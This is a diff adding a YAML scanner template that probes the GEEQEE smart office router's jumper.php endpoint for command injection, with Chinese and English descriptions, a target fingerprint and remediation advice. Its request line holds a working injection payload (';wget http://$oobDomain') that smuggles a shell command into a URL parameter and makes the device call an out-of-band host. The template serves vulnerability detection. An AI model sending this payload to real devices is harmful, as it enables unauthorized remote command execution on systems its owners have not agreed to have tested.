@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0412
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /notice/jumper.php?t=;wget%20http://$oobDomain
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 极企智能办公路由接口jumper.php存在RCE漏洞
+    Description: |-
+      极企智能办公路由接口jumper.php存在命令执行漏洞，导致服务器权限沦陷。
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】xxx.dnslog.cn
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹：app="GEEQEE-极企智能办公路由"
+  en:
+    Name: GEEQEE Smart Office Router jumper.php RCE Vulnerability
+    Description: |-
+      A command execution vulnerability exists in the jumper.php endpoint of the GEEQEE smart office router, leading to full server compromise.
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`. As long as the target actually initiates an outbound connection, the callback platform records a DNS hit — hard evidence that the code/command really executed; no echo required.
+      [Prerequisites] A callback platform must be configured for the task; if it is not configured, `$oobDomain` is an empty string, the domain in the payload becomes an empty domain (harmless), and this template reports no match.
+      [Original corpus domain] xxx.dnslog.cn
+    Solution: Do not pass untrusted input to code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict server-initiated outbound connections at the egress side (significantly reduces the exploitability of this class of vulnerabilities).
+    AffectedProducts: 'Fingerprint: app="GEEQEE-极企智能办公路由"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
